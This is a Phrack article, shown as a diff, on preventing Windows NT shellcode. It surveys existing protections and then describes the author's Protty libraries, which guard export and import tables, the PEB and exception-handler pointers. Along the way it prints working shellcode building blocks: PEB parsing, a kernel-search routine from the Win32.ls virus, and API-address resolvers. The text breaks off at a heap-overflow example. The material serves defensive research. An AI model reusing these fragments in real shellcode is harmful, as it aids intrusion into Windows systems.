@@ -1,0 +1,2334 @@
+Phrack_Inc — Phrack Inc. Volume 11 Issue 63 File 15
+
+Phrack Inc. Volume 11 Issue 63 File 15
+eZine lover (@eZine)
+Published in 
+Phrack Inc
+ · 7 years ago
+
+  
+
+                           ==Phrack Inc.== 
+
+              Volume 0x0b, Issue 0x3f, Phile #0x0f of 0x14 
+
+|=---------------------------------------------------------------------=| 
+|=---------------=[ NT shellcodes prevention demystified ]=------------=| 
+|=---------------------------------------------------------------------=| 
+|=---------------=[by Piotr Bania <bania.piotr@gmail.com>]=------------=| 
+
+ 
+                                              What was alive is now dead;  
+                                                   all that was beautiful 
+                                       is now the ugliness of devastation 
+                                          And yet I do not altogether die  
+                                             what is indestructible in me  
+                                                                 remains!  
+
+                                                   - Karol Wojtya, 
+                                                     Sophie Arie in Rome 
+
+                         ...this short thing is dedicated to You - R.I.P 
+		                    ...a glorious era has already ended. 
+
+ 
+
+ 
+--[ Contents 
+
+ 
+   I.    Introduction 
+
+   II.   Known protections 
+
+    II.A  - Hooking API functions and stack backtracing. 
+
+    II.B  - Security cookie authentication (stack protection) 
+  
+    II.C  - Additional mechanisms - module rebasing 
+
+   III.  What is shellcode and what it "must do" 
+
+   IV.   Getting addresses of kernel/needed functions - enemy study 
+	 
+    IV.A   - getting kernel address (known mechanisms) 
+     
+     IV.A.A  -  PEB (Process Environment Block) parsing 
+     
+     IV.A.B  -  searching for kernel in memory    
+
+    IV.B   - getting API addresses (known methods) 
+
+     IV.B.A  -  export section parsing  
+
+     IV.B.B  -  import section parsing  
+
+   V.	New prevention techniques 
+    
+   VI.	Action - few samples of catched shellcodes 
+
+   VII.  Bad points (what you should know) - TODO 
+
+   VIII. Last words 
+
+   IX.   Code 
+
+   X.    References 
+
+ 
+
+ 
+--[ I.    Introduction 
+
+ 
+Nowadays there are many exploit prevention mechanisms for windows but each  
+of them can by bypassed (according to my information). Reading this  
+article keep in mind that codes and information provided here will  
+increase security of your system but it doesn't mean you will be  
+completely safe (cut&paste from condom box user manual). 
+
+ 
+--[ II.   Known protections 
+
+ 
+Like I said before, today there exist many commercial prevention  
+mechanisms. Here we will get a little bit deeper inside of most common  
+ring3 mechanisms.  
+
+ 
+II.A   Hooking API functions and stack backtracing 
+-------------------------------------------------- 
+
+Many nowadays buffer overflows protectors are not preventing the buffer  
+overflow attack itself, but are only trying to detect running shellcode.  
+Such BO protectors usually hook API functions that usually are used by  
+shellcode. Hooking can be done in ring3 (userland) or kernel level (ring0,  
+mainly syscalls and native api hooking). Lets take a look at example of  
+such actions: 
+
+ 
+stack backtracing 
+----------------- 
+
+Lets check the NGSEC stack backtracing mechanism, now imagine a call was  
+made to the API function hooked by NGSEC Stack Defender. 
+
+So when a call to any of hooked APIs is done, the main Stack Defender  
+mechanism stored in proxydll.dll will be loaded by the hooked function  
+stored in .reloc section. Then following tests will be done: 
+
+ 
+Generally this comes up as params for the proxydll function (all of the  
+arguments are integers): 
+assume:	 argument 1 = [esp+0ch] - its "first" passed argument to the  
+		      function this is always equal to the stack address  
+                      0xC bytes from the ESP. 
+         argument 2 = address from where hooked api was called  
+         argument 3 = some single integer (no special care for this one) 
+	 argument 4 = stack address of given param thru hooked API call 
+          
+
+MAIN STEPS: 
+- I. 	- execute VirtualQuery [1] on [esp+0Ch] (stack address)-LOCATION1 
+- II. 	- execute VirtualQuery [1] on call_ret address - LOCATION2 
+- III.	- if LOCATION1 allocation base returned in one of the members of 
+	  MEMORY_BASIC_INFORMATION [2] is equal to the LOCATION2  
+          allocation base then the call is comming for the stack space.  
+          Stack Defender kills the application and reports attack probe to  
+          the user. If not next step is executed. 
+- IV. 	- call IsBadWritePtr [3] on location marked as LOCATION2 (addres  
+          of caller). If the API returns that location is writeable Stack  
+          Defender finds it as a shellcode and kills the application. If  
+          location is not writeable StackDefender executes the original  
+          API. 
+
+ 
+
+ 
+
+hooking exported API functions  
+------------------------------ 
+
+When module exports some function it means that it's making this fuction  
+usable for other modules. When such function is exported, PE file includes 
+an information about exported function in so called export section.  
+Hooking exported function is based on changing the exported function  
+address in AddressOfFunctions entry in the export section. The great and  
+one of the first examples of such action was very infamous i-worm.Happy  
+coded by french virus writter named as Spanska. This one hooks send and  
+connects APIs exported from WSOCK32.DLL in order to monitor all outgoing  
+messages from the infected machine. This technique was also used by one of  
+the first win32 BO protectors - the NGSEC's Stack Defender 1.10. The NGSEC  
+mechanism modifies the original windows kernel (kernel32.dll) and hooks  
+the following functions: 
+
+(the entries for each of the exported functions in EAT (Export Address  
+Table) were changed, each function was hooked and its address was  
+"repointed" to the .reloc section where the filtering procedure will  
+be executed) 
+
+- WinExec 
+- CreateProcessW 
+- CreateProcessA 
+- LoadLibraryExA 
+- LoadLibraryExW 
+- OpenFile  
+- CreateThread 
+- CreateRemoteThread 
+- GetProcAddress 
+- LoadModule 
+- CreateFileA 
+- CreateFileW  
+- _lopen 
+- _lcreat 
+- CopyFileA 
+- CopyFileW 
+- CopyFileExA  
+- CopyFileExW  
+- MoveFileA  
+- MoveFileExW 
+- LockFile 
+- GetModuleHandleA 
+- VirtualProtect 
+- OpenProcess 
+- GetModuleHandleW 
+- MoveFileWithProgressA 
+- MoveFileWithProgressW  
+- DeleteFileA  
+
+ 
+
+ 
+inline API hooking 
+------------------ 
+
+This technique is based on overwritting the first 5 bytes of API function 
+with call or unconditional jump.  
+
+I must say that one of the first implementations of such "hooking"  
+technique (well i don't mean the API hooking method excatly) was described 
+by GriYo in [12]. The feature described by GriYo was named "EPO" -  
+"Entry-point Obscuring". Instead of changing the ENTRYPOINT of PE file [9] 
+GriYo placed a so called "inject",a jump or call to virus inside host code 
+but far away from the file entry-point. This EPO technique makes a virus  
+detection much much harder... 
+
+Of course the emulated bytes must be first known by the "hooker". So it  
+generally must use some disassembler engine to determine instructions  
+length and to check its type (i think you know the bad things can happen  
+if you try to run grabbed call not from native location). Then those  
+instructions are stored locally and after that they are simply executed  
+(emulated). After that the execution is returned to native location. Just 
+like the schema shows. 
+
+Inline API hooking feature is also present in Detours library developed  
+by Microsoft [4]. Here is the standard sample how hooked function looks  
+like: 
+
+	BEFORE: 
+	;----------SNIP-------------------------------------------- 
+	CreateProcesA: 		push ebp		; 1 bytes 
+			        mov ebp,esp		; 2 bytes 
+			        push 0			; 2 bytes 
+			        push dword ptr [ebp+2c] 
+				... 
+	;----------SNIP-------------------------------------------- 
+
+	AFTER (SCHEMA): 
+	;----------SNIP-------------------------------------------- 
+	CreateProcessA:		jmp hooked_function 
+	where_ret:		push dword ptr [ebp+2c] 
+				... 
+
+ 
+	hooked_function:	pushfd			; save flags 
+				pushad			; save regs 
+				call do_checks		; do some checks 
+				popad			; load regs 
+				popfd			; loadflags 
+				 
+				push ebp		; emulation 
+				mov ebp,esp		; of original 
+				push 0			; bytes 
+
+				push offset where_ret	; return to 
+				ret			; original func. 
+
+ 
+	;----------SNIP-------------------------------------------- 
+
+Such type of hooking method was implemented in Okena/CSA and Entercept 
+commercial mechanisms. When the hooked function is executed, BO prevention 
+mechanism does similiar checks like in described above. 
+
+However BO preventers that use such feature can be defeat easily. Because  
+I don't want to copy other phrack articles I suggest you looking at 
+"Bypassing 3rd Party Windows Buffer Overflow Protection" [5] (phrack#62). 
+It is a good article about bypassing such mechanisms. 
+
+II.B   Security cookie authentication (stack protection) 
+-------------------------------------------------------- 
+
+This technique was implemented in Windows 2003 Server, and it is very 
+often called as "build in Windows 2003 Server stack protection". In 
+Microsoft Visual C++ .NET Microsoft added a "/GS" switch (default on) 
+which place security cookies while generating the code. The cookie 
+(or canary) is placed on the stack before the saved return address  
+when a function is called. Before the procedure returns to the caller  
+the security cookie is checked with its "prototype" version 
+stored in the .data section. If the buffer overflow occurs the cookie 
+is overwritten and it mismatches with the "prototype" one. This is the 
+sign of buffer overflow. 
+
+ 
+Bypassing this example was well documented by David Litchfield so I 
+advice you to take a look at the lecture [6]. 
+
+ 
+II.C   Additional mechanisms - module rebasing 
+---------------------------------------------- 
+
+When we talk about buffer overflow prevention mechanism we shouldn't  
+forget about so called "module rebasing". What is the idea of this  
+technique? Few chapters lower you have an example code from "searching for 
+kernel in memory" section, there you can find following variables: 
+
+ 
+	;----------SNIP-------------------------------------------- 
+	; some of kernel base values used by Win32.ls 
+	_kernells           label 
+	dd 077e80000h - 1   ;NT 5 
+	dd 0bff70000h - 1   ;w9x 
+	dd 077f00000h - 1   ;NT 4 
+	dd -1 
+	;----------SNIP-------------------------------------------- 
+
+Like you probably know only these kernel locations in the table will be 
+searched, what happens if shellcode doesn't know the imagebase of 
+needed module (and all the search procedures failed)? Answer is easy 
+shellcode can't work and it quits/crashes in most cases. 
+
+How the randomization is done? Generally all PE files(.exe/.dlls etc. etc) 
+have an entry in the PE record (offset 34h) which contains the address  
+where the module should be loaded. By changing this value we are able to  
+relocate the module we want, of course this value must be well calculated  
+otherwise your system can be working incorrectly. 
+
+Now, after little overview of common protections we can study the 
+shellcode itself. 
+
+ 
+--[ III.  What is shellcode and what it "must do" 
+
+For those who don't know: Shellcode is a part of code which does all the  
+dirty work (spawns a shell / drops trojans / bla bla) and it's a core of  
+exploit.  
+
+What windows shellcode must do? Lets take a look at the following sample  
+schema: 
+
+1) - getting EIP 
+2) - decoding loop if it's needed 
+3) - getting addresses of kernel/needed functions 
+4) - spawning a shell and all other dirty things 
+
+If you read assumptions (point II) and some other papers you will  
+probably know that there is no way to cut third point from shellcode  
+schema.  Every windows shellcode must obtain needed data and that's a step 
+we will try to detect. 
+
+Of course shellcode may use the hardcoded kernel value or hardcoded API  
+values. That doesn't mean that shellcode will be not working, but  
+generally things get harder when attacker doesn't know the victim machine  
+(version of operating system - different windows = different kernel  
+addresses) or when the victim machine works with some protection levels  
+like image base rebasing. Generally hardcoding those values decreases the  
+success level of the shellcode. 
+
+ 
+
+--[ IV.   Getting addresses of kernel/needed functions - enemy study 
+
+This chapter describes shortly most common methods used in shellcodes. To  
+dig more deeply inside the stuff I advice you to read some papers from the  
+Reference section 
+
+--[ IV.A   - getting kernel address (known mechanisms) 
+
+IV.A.A  -  PEB (Process Environment Block) parsing 
+-------------------------------------------------- 
+
+PEB (Process Environment Block) parsing - the following method was first  
+introduced by the guy called Ratter [7] from infamous 29A group. By  
+parsing the PEB_LDR_DATA we can obtain information about all currently 
+loaded modules, like following example shows: 
+
+	;----------SNIP-------------------------------------------- 
+
+	mov eax,dword ptr fs:[30h]	; EAX is now PEB base 
+	mov eax,dword ptr [eax+0ch]	; EAX+0Ch = PEB_LDR_DATA 
+	mov esi,dword ptr [eax+1ch]	; get the first entry 
+
+	mov ebx,[esi+08h]		; EBX=ntdll imagebase 
+
+	module_loopx: 
+	lodsd 
+	mov ebx,[eax+08h]		; EBX=next dll imagebase 
+	test ebx,ebx 
+	jz @last_one_done 
+	int 3 
+	mov esi,eax			; continue search 
+	jmp module_loopx 
+
+	;----------SNIP--------------------------------------------- 
+
+ 
+
+IV.A.B  -  searching for kernel in memory    
+----------------------------------------- 
+
+searching for kernel in memory - this example scans/tries different kernel  
+locations (for different windows versions) and searches for MZ and PE  
+markers, the search progress works together with SEH frame to avoid access  
+violations.  
+
+Here is the example method (fragment of Win32.ls virus):  
+
+ 
+	;----------SNIP-------------------------------------------- 
+       
+	cld                                        
+	lea esi,[ebp + offset _kernells - @delta] ; load the kernel  
+                                                  ; array 
+
+	@nextKernell: 
+	lodsd                ; load on base to EAX 
+	push esi             ; preserve ESI (kernel array location) 
+	inc eax              ; is this the last one ? (-1+1=0) 
+	jz @bad              ; seems so -> no kernel base matched 
+
+	push ebp             ; preserve EBP (delta handler) 
+	call @kernellSEH     ; check the loaded base 
+
+	mov esp,[esp + 08h]  ; restore the stack 
+           
+	@bad1: 
+	pop dword ptr fs:[0] ; restore old SEH frame 
+	pop eax              ; normalize the stack 
+	pop ebp              ; load delta handle 
+	pop esi              ; go back to kernel array 
+	jmp @nextKernell     ; and check another base 
+
+	@bad: 
+	pop eax              ; no kernel found, virus 
+	jmp @returnHost      ; returning to host 
+  
+	; some of kernel base values used by Win32.ls 
+	_kernells           label 
+	dd 077e80000h - 1   ;NT 5 
+	dd 0bff70000h - 1   ;w9x 
+	dd 077f00000h - 1   ;NT 4 
+	dd -1 
+  
+	@kernellSEH: 
+	push dword ptr fs:[0]         ; setup new SHE handler 
+	mov dword ptr fs:[0],esp 
+	mov ebx,eax                   ; EBX=imagebase 
+	xchg eax,esi      
+	xor eax,eax 
+	lodsw                         ; get first 2 bytes from imagebase 
+	not eax                       ; is it MZ? 
+	cmp eax,not 'ZM'              ; compare 
+	jnz @bad1                     ; it isn't check next base 
+	mov eax,[esi + 03ch]          ; MZ is found now scan for PE sign 
+	add eax,ebx                   ; normalize (RVA2VA) 
+	xchg eax,esi                   
+	lodsd                         ; read 4 bytes 
+	not eax		 
+	cmp eax,not 'EP'              ; is it PE? 
+	jnz @bad1                     ; nope check next base 
+           
+	pop dword ptr fs:[0]          ; return (setup) old SEH 
+	pop eax ebp esi               ; clear stack 
+	                              ; EBX is now valid kernel base 
+      
+	;----------SNIP-------------------------------------------- 
+
+ 
+--[ IV.B   - getting API addresses (known methods) 
+
+ 
+IV.B.A  -  export section parsing  
+--------------------------------- 
+
+export section parsing - when the module (usually kernel32.dll) base is  
+located, shellcode can scan export section and find some API functions  
+needed for later use. Usually shellcode is searching for GetProcAddress()  
+function address, then it is used to get location of the others APIs.  
+
+Following code parses kernel32.dll export section and gets address of  
+GetProcAddress API: 
+
+	;----------SNIP-------------------------------------------- 
+	; EAX=imagebase of kernel32.dll 
+
+	xor ebp,ebp		      ; zero the counter 
+	mov ebx,[eax+3ch]	      ; get pe header 
+	add ebx,eax		      ; normalize 
+
+	mov edx,[ebx+078h]	      ; export section RVA 
+	add edx,eax		      ; normalize 
+
+	mov ecx,[edx+020h]            ; address of names 
+	add ecx,eax                   ; normalize 
+	mov esi,[edx+01ch]            ; address of functions 
+	add esi,eax	              ; normalize 
+
+	loop_it: 
+	mov edi,[ecx]                 ; get one name 
+	add edi,eax                   ; normalize 
+	cmp dword ptr [edi+4],'Acor'  ; is it GetP-rocA-ddress ?? :) 
+	jne @l                        ; nope -> jump to @l 
+
+	                              ; yes it is 
+	add esi,ebp	              ; add out counter 
+	mov esi,[esi]                 ; get the address 
+	add esi,eax	              ; normalize 
+	int 3	                      ; ESI=address of GetProcAddress 
+
+	@l: 
+	add ecx,4                     ; to next name 
+	add ebp,4                     ; update counter (dwords) 
+	jmp loop_it	              ; and loop it again 
+
+	;----------SNIP-------------------------------------------- 
+
+ 
+
+IV.B.B  -  import section parsing  
+--------------------------------- 
+
+import section parsing - 99% of hll applications import  
+GetProcAddress/LoadLibraryA, it means that their IAT (Import Address  
+Table) includes address and name string of the mentioned functions.  
+If shellcode "knows" the imagebase of target application it can easily  
+grab needed address from the IAT.  
+
+Just like following code shows: 
+
+ 
+	;----------SNIP-------------------------------------------- 
+	;following example gets LoadLibraryA address from IAT 
+
+	IMAGEBASE 		equ 00400000h  
+
+	mov ebx,IMAGEBASE 
+	mov eax,ebx 
+	add eax,[eax+3ch]                     ; PE header 
+
+	mov edi,[eax+80h]                     ; import RVA 
+	add edi,ebx                           ; normalize 
+	xor ebp,ebp 
+
+	mov edx,[edi+10h]                     ; pointer to addresses 
+	add edx,ebx                           ; normalize 
+
+	mov esi,[edi]                         ; pointer to ascii strings 
+	add esi,ebx                           ; normalize 
+
+	@loop: 
+	mov eax,[esi] 
+	add eax,ebx 
+	add eax,2 
+	cmp dword ptr [eax],'daoL'            ; is this LoadLibraryA? 
+	jne @l 
+	 
+	add edx,ebp                           ; normalize 
+	mov edx,[edx]                         ; edx=address of  
+	int 3				      ; LoadLibraryA 
+
+	@l: 
+	add ebp,4                             ; increase counter 
+	add esi,4                             ; next name 
+	jmp @loop                             ; loop it 
+
+        ;----------SNIP-------------------------------------------- 
+
+ 
+After this little introduction we can finally move to real things. 
+
+ 
+--[ V.    New prevention techniques 
+
+ 
+While thinking about buffer overflow attacks I've noticed that methods 
+from chapter IV are most often used in shellcodes. And thats the thing 
+I wanted to prevent, I wanted to develop prevention technique which acts  
+in very early stage of shellcode execution and here are the results of  
+my work: 
+
+Why two Protty libraries / two techniques of prevention?  
+
+When I have coded first Protty (P1) library it worked fine except some 
+Microsoft products like Internet Explorer, Explorer.exe (windows manager)  
+etc. in thoose cases the prevention mechanisms eat all cpu. 
+I simply got nervous and I have rebuilt the mechanisms and that's how  
+second Protty (P2) library was born. Im describing them both because  
+everything that gives any bit of knowledge is worth describing :) Anyway  
+Im not saying the second one is perfect each solution got its bad and 
+good points. 
+
+What I have done - the protection features: 
+- protecting EXPORT section - protecting function addresses array  
+  (any exe/dll library) 
+- IAT RVA killer (any exe/dll library) 
+- protecting IAT - protecting functions names array (any exe/dll library) 
+- protecting PEB (Process Environment Block) 
+- disabling SEH/Unhandled Exception Filter usage 
+- RtlEnterCrticialSection pointer protector 
+
+ 
+NOTE: 	All those needed pointers (IMPORT/EXPORT sections) are found in  
+	similiar way like in IVth chapter. 
+
+ 
+
+FEATURE: EXPORT SECTION PROTECTION (protecting "function addresses array") 
+------- 
+
+Every shellcode that parses EXPORT section (mainly kernel32.dll one) want 
+to get to exported function addresses, and that's the thing I tried to 
+block, here is the technique: 
+
+Algorithm/method for mechanism used in Protty1 (P1): 
+--------------------------------------------------- 
+
+1. Allocate enough memory to handle Address Of Functions table from 
+   the export section. 
+
+     Address of Function table is an array which cointains addresses  
+     of exported API functions, like here for KERNEL32.DLL: 
+
+     D:\>tdump kernel32.dll kernel32.txt & type kernel32.txt 
+
+ 
+	(...snip...) 
+	Name                   RVA       Size   
+    	------------------  --------  -------- 
+    	Exports             0006D040  00006B39 
+	(...snip...) 
+
+ 
+	Exports from KERNEL32.dll 
+        942 exported name(s), 942 export addresse(s).  Ordinal base is 1. 
+
+     	Ordinal RVA       Name 
+     	------- --------  ---- 
+     	0000    000137e8  ActivateActCtx 
+     	0001    000093fe  AddAtomA 
+     	0002    0000d496  AddAtomW 
+     	0003    000607c5  AddConsoleAliasA 
+     	0004    0006078e  AddConsoleAliasW 
+     	0005    0004e0a1  AddLocalAlternateComputerNameA 
+     	0006    0004df8c  AddLocalAlternateComputerNameW 
+
+    	(...snip...) 
+
+ 
+   	Where RVA values are entries from Address of Functions table, so  
+        if first exported symbol is ActivateActCtx, first entry of Address 
+        of Function will be its RVA. The size of Address of Functions  
+        table depends on number of exported functions. 
+
+	All those IMPORT / EXPORT sections structures are very well  
+        documented in Matt Pietrek, "An In-Depth Look into the Win32  
+        Portable Executable File Format" paper [9]. 
+
+ 
+2. Copy original addresses of functions to the allocated memory. 
+3. Make original function addresses entries writeable. 
+4. Erase all old function addresses. 
+5. Make erased function addresses entries readable only. 
+6. Update the pointer to Address of Functions tables and point it to our 
+   allocated memory: 
+   - Make page that contains pointer writeable. 
+   - Overwrite with new location of Address of Function Table 
+   - Make page that contains pointer readable again. 
+
+ 
+7. Mark allocated memory (new function addresses) as PAGE_NOACCESS. 
+
+   We couldn't directly set the PAGE_NOACCESS protection to original  
+   function addresses because some other data in the same page must be  
+   also accessible (well SAFE_MEMORY_MODE should cover all cases even when 
+   protection of original page was changed to PAGE_NOACCESS - however such 
+   action increases CPU usage of the mechanism). The best way seems to be 
+   to allocate new memory region for it. 
+
+   What does the PAGE_NOACCESS protection? : 
+
+   - PAGE_NOACCESS disables all access to the committed region of pages.  
+     An attempt to read from, write to, or execute in the committed region 
+     results in an access violation exception, called a general protection 
+     (GP) fault. 
+
+   Now all references to the table with function addresses will cause an 
+   access violation exception, the description of the exception checking  
+   mechanism is written in next chapter ("Description of mechanism  
+   implemented in ..."). 
+
+ 
+    
+
+Just like the schema shows (A. - stands for "address"): 
+
+ --- SNIP --- START OF SCHEMA. 1a 
+
+    SOME PE MODULE 
+  ------------------ 
+ |  export section  | 
+ |------------------| 
+ |       start	    |	     + imagebase 
+ |       (...)      |        -----------> OLD ARRAY WITH FUNCTIONS ADDRS 
+ |------------------|       | 
+ | NUMBER OF NAMES  |       | 
+ |------------------|BEFORE^|  AFTER> 
+ | A. OF FUNCTIONS  |------------------- 
+ |------------------|         + --//--  | 
+ | A. OF NAMES      |                   |   (NEWLY ALLOCATED MEMORY)   
+ |------------------|                    -> NEW ARRAY WITH FUNCTIONS ADDRS 
+ | A. OF ORDINALS   |                                | 
+ |------------------|                         ----------------- 
+ |       (...)      |                        | function 1 addr | /  PAGE  
+ |        end       |                        | function 2 addr |-    NO  
+  ------------------                         | ...             | \ ACCESS 
+                                              -----------------    RIGHTS  
+
+				  ALL FUNCTION ADDRESSES IN OLD ARRAY 
+                                  WERE PERMANENTLY OVERWRITTEN WITH NULL! 
+
+ 
+  
+
+ --- SNIP --- END OF SCHEMA. 1a 
+
+ 
+Algorithm/method for mechanism used in Protty2 (P2): 
+--------------------------------------------------- 
+1. Allocate enough memory to handle Address Of Functions table from 
+   the export section. 
+2. Copy original addresses to the allocated memory. 
+3. Make original function addresses entries writeable. 
+4. Erase all old function addresses. 
+5. Make erased function addresses entries readable only. 
+6. Make pointer to Address Of Functions writeable. 
+7. Allocate small memory array for decoy (with PAGE_NOACCES rights). 
+8. Write entry to protected region lists. 
+8. Update the pointer to Address Of Functions and point it to our  
+   allocated decoy. 
+9. Update protected region list (write table entry) 
+10.Make pointer to Address Of Function readable only. 
+
+ 
+ --- SNIP --- START OF SCHEMA. 1b 
+
+    SOME PE MODULE 
+  ------------------ 
+ |  export section  | 
+ |------------------| 
+ |       start	    |	     + imagebase 
+ |       (...)      |        -----------> OLD ARRAY WITH FUNCTIONS ADDRS 
+ |------------------|       | 
+ | NUMBER OF NAMES  |       | 
+ |------------------|BEFORE^|  AFTER> 
+ | A. OF FUNCTIONS  |------------------- 
+ |------------------|         + --//--  | 
+ | A. OF NAMES      |                   |       ------------ /PAGENOACCESS  
+ |------------------|                    ->    |    DECOY   |-    RIGHTS  
+ | A. OF ORDINALS   |                           ------------ \ 
+ |------------------|                          
+ |       (...)      |                   Somewhere in memory:      
+ |        end       |                   (allocated memory with functions      
+  ------------------                     address entries): 
+                                                || 
+                                         ----------------- 
+  			                | function 1 addr |  
+                                        | function 2 addr | 
+                                        | ...             |  
+                                         -----------------   
+
+				  ALL FUNCTION ADDRESSES IN OLD ARRAY 
+                                  WERE PERMANENTLY OVERWRITTEN WITH NULL! 
+
+ --- SNIP --- END OF SCHEMA. 1b 
+
+ 
+What have I gained by switching from the first method (real arrays) to the  
+second one (decoys)? 
+
+The answer is easy. The first one was pretty slow solution (all the time i 
+needed to deprotect the region and protect is again) in the second one i  
+don't have to de-protect and protect the real array, the only thing i need 
+to do  is update the register value and make it point to the orginal  
+requested body.  
+
+ 
+
+FEATURE: IMPORT SECTION PROTECTION (protecting "functions names array" +  
+-------  IAT RVA killer) 
+
+IAT RVA killer mechanism for both Protty1 (P1) and Protty2 (P2) 
+--------------------------------------------------------------- 
+
+All actions are similar to those taken in previous step, however here we  
+are redirecting IMPORTS function names and overwriting IAT RVA (with  
+pseudo random value returned by GetTickCount - bit swapped). 
+
+And here is the schema which shows IAT RVA killing: 
+
+ --- SNIP --- START OF SCHEMA. 2 
+
+ 
+    SOME PE MODULE 
+  ------------------ 
+ |    NT HEADER     | 
+ |------------------| 
+ |      start       |          + imagebase 
+ |      (...)       |         ------------> MODULE IMPORT SECTION  
+ |------------------|        | 
+ | EXPORT SIZE      |        | 
+ |------------------| BEFORE^|    AFTER> 
+ | IMPORT RVA       |---------------------> NO EXISTING LOCATION (*) 
+ |------------------|          + --//-- 
+ | IMPORT SIZE      | 
+ |------------------| 
+ |      (...)       | 
+ |       end        | 
+  ------------------ 
+
+ 
+  (*) - the IMPORT RVA is overwritten with value returned by GetTickCount 
+        swaped one time, generally it's kind of idiotic action because  
+        many of you can assume such operation can give a drastic effect  
+        with application stability. Well you are wrong, overwritting the  
+	IMPORT RVA >after< successful loading of any pe module has no  
+        right to cause instability (atleast it worked in my case, remeber 
+	this is windows and you are messing a lot ...) 
+
+ 
+ --- SNIP --- END OF SCHEMA. 2 
+
+ 
+And here's the one describing protecting "functions names array", for 
+Protty1 (P1): 
+
+ 
+ --- SNIP --- START OF SCHEMA. 3a 
+
+ 
+    SOME PE MODULE 
+  ------------------ 
+ |  import section  |             +blabla 
+ |------------------|            ----------> ARRAY OF FUNCTION NAMES 
+ |       start	    |	        | 
+ |       (...)      |           | 
+ |------------------|  BEFORE^  |   AFTER> 
+ | A. OF NAMES      |----------------------> (NEWLY ALLOCATED MEMORY) 
+ |------------------|             +blabla    NEW ARRAY OF FUNCTION NAMES 
+ |      (...)       |                                | 
+ |       end        |                         ----------------- 
+  ------------------                         | "Function1",0   |/  PAGE  
+                                             | "Function2",0   |-   NO 
+                                             | "Function3",0   |\ ACCESS  
+                                              -----------------   RIGHTS 
+
+ 
+                              ALL NAMES IN OLD NAMES OF FUNCTIONS ARRAY 
+                              WERE PERMANENTLY OVERWRITTEN BY NULL 
+
+ 
+
+ NOTE: I have choosed Address Of Names array, because it is much less  
+       accessed memory region than Address Of Functions array - so 
+       less CPU consumption (but bit more unsecure - you can do it 
+       yourself). 
+
+ 
+ --- SNIP --- END OF SCHEMA. 3a 
+
+And here's the one describing protecting "functions names array", for 
+Protty1 (P2): 
+
+ --- SNIP --- START OF SCHEMA. 3b 
+
+ 
+    SOME PE MODULE 
+  ------------------ 
+ |  import section  |             +blabla 
+ |------------------|            ----------> ARRAY OF FUNCTION NAMES 
+ |       start	    |	        | 
+ |       (...)      |           | 
+ |------------------|  BEFORE^  |   AFTER>    ------------- /  PAGE 
+ | A. OF NAMES      |----------------------> |    DECOY    |-NO ACCESS 
+ |------------------|             +blabla     ------------- \ RIGHTS 
+ |      (...)       |                        
+ |       end        |                        
+  ------------------                Somewhere in memory:   
+                                    (allocated memory with original 
+                                     function names): 
+                                	   || 
+                                    ----------------- 
+                                   | "Function1",0   | 
+                                   | "Function2",0   | 
+                                   | "Function3",0   | 
+                                    -----------------  
+
+ 
+                              ALL NAMES IN OLD NAMES OF FUNCTIONS ARRAY 
+                              WERE PERMANENTLY OVERWRITTEN BY NULL 
+
+ --- SNIP --- END OF SCHEMA. 3b 
+
+ 
+FEATURE: PEB (Process Environment Block) protection (PEB_LDR_DATA)  
+------- 
+
+Algorithm/method for mechanism used in Protty1 (P1): 
+--------------------------------------------------- 
+1. Get PEB_LDR_DATA [7] structure location  
+2. Update the region list 
+3. Mark all PEB_LDR_DATA [7] structure as PAGE_NO_ACCESS 
+
+ 
+ --- SNIP --- START OF SCHEMA. 4a 
+
+  ------------------ 
+ |   PEB_LDR_DATA   |\ 
+ |      ....        |---- NOW MARKED WITH PAGE_NOACCESS. 
+ |      ....        |/   
+  ------------------ 
+
+ --- SNIP --- END OF SCHEMA. 4a 
+
+ 
+Algorithm/method for mechanism used in Protty2 (P2): 
+--------------------------------------------------- 
+1. Get InInitializationOrderModuleList [7] structure location  
+2. Write table entry (write generated faked address) 
+3. Write table entry (write original location of InInitOrderML...) 
+4. Change the pointer to InInitializationOrderModuleList, make it 
+   point to bad address. 
+
+Here is the schema (ML stands for ModuleList): 
+
+ --- SNIP --- START OF SCHEMA. 4b 
+
+    [PEB_LDR_DATA]: 
+
+  ------------------ 
+ |     Length       | 
+ |------------------| 
+ |   Initialized    | 
+ |------------------|                      -------------------------- 
+ |    SsHandle      |                     |LIST_ENTRY InInit.OrderML | 
+ |------------------|          .--------> |                          | 
+ |  InLoadOrderML   |          |           -------------------------- 
+ |------------------|          | 
+ | InMemoryOrderML  |          | 
+ |------------------|  BEFORE^ | AFTER>     
+ |  InInit.OrderML  |-------------------->     RANDOM MINUS VALUE 
+ |------------------|                        (not existing location) 
+  ------------------ 
+
+ 
+ NOTE:  why MINUS VALUE? Generally I choose minus one because there 
+	is no minus valid location and this will generate a exception 
+	for sure, anyway this value can be changed and we can add a DECOY 
+	memory area like in upper cases (but in this case region size  
+	should be bigger). Minus value can be used for shellcodes to 
+	find protection occurency - however if anybody wanna play... 
+
+ 
+ --- SNIP --- END OF SCHEMA. 4b 
+
+ 
+
+FEATURE: Disabling SEH / Unhandled Exception Filter pointer usage. 
+------- 
+
+Description for both Protty1 (P1) and Protty 2 (P2) 
+--------------------------------------------------- 
+
+Every time access violation exception occurs in protected program,  
+prevention mechanism tests if the currently active SEH frame points  
+to writeable location, if so Protty will stop the execution.  
+
+If UEF_HEURISTISC is set to TRUE (1) Protty will check that actual 
+set Unhandled Exception Filter starts with prolog (push ebp/mov ebp,esp) 
+or starts with (push esi/mov esi,[esp+8]) otherwise Protty will kill 
+the application. After this condition Protty checks that currently 
+active Unhandled Exception Filter is writeable if so application 
+is terminated (this also stands out for the default non heuristisc 
+mode). 
+
+Why UEF? Unhandled Exception Filter is surely one of the most used 
+methods within exploiting windows heap overflows. The goal of this 
+method is to setup our own Unhandled Filter, then when any unhandled 
+exception will occur attackers code can be executed. Normally attacker 
+tries to set UEF to point to call dword ptr [edi+78h], because 
+78h bytes past EDI there is a pointer to the end of the buffer. 
+To get more description of this exploitation technique check point [8]  
+from Reference section. 
+
+NOTE: Maybe there should be also a low HEURISTICS mode with  
+      jmp dword ptr [edi+78h] / call dword ptr [edi+78h] occurency 
+      checker, however the first one covers them all. 
+
+ 
+
+FEATURE: RtlEnterCrticialSection pointer protector 
+------- 
+
+Description for both Protty1 (P1) and Protty 2 (P2) 
+--------------------------------------------------- 
+
+Like in above paragraph, library checks if pointer to  
+RtlEnterCriticalSection pointer has changed, if it did, prevention  
+library immediately resets the original pointer and stops the program  
+execution.  
+
+RtlEnterCritical pointer is often used in windows heap overflows  
+exploitation.  
+
+Here is the sample attack: 
+
+	(sample scenerio of heap overflow) 
+	;----------SNIP-------------------------------------------- 
